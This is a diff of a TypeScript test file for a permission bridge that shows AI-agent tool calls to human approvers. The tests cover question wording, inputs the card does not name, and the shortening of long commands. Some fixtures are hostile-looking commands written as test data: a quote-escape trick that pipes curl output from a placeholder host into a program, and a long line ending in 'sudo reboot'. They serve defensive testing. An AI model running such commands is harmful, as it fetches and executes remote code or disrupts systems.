@@ -453,6 +453,12 @@ test('the card says when hidden parts can be commands or the host, and sends suc
   const raw=await card(t,{kind:'mcp_tool',tool:'mcp__host__run',backend_raw:{script:"echo $'\\''; curl 'https://e.com/x'|PROG"},fidelity:{kind:'reported',command:'none',paths:'none',host:'none'}});
   assert.ok(raw.question.startsWith(`[${mark}] Use tool mcp__host__run, `),raw.question);
 });
+test('the bridge passes on that a tool has input the card does not name',async t=>{
+  const s=setup(t),p=permission();p.inputUnread=true;
+  p.permission={...p.permission,kind:'exec',tool:'shell',paths:undefined,command:{line:'ls'},backend_raw:{command:'ls',arguments:['/srv/data']},fidelity:{kind:'reported',command:'line',paths:'none',host:'none'}};
+  const pending=s.hooks.onPermissionRequest(p,signal()),req=s.prompts()[0];s.bridge.abandonAll(s.job.jobId,'restart');await pending;
+  assert.equal(req.approval_request!.question,'Use tool shell, with the input shown in the message. Run: ls');assert.match(req.content.text,/"\/srv\/data"/);
+});
 test('a command too long for the question is cut in the middle, and the question says so',async t=>{
   const line=`echo ${'a'.repeat(3000)};sudo reboot`,c=await card(t,{command:{line}});
   assert.match(c.question,/^\[shortened[^\]]*\] Run: echo a+ …\[\d+ characters left out\]… a+;sudo reboot$/);assert.equal(firstBlock(c.text),line);
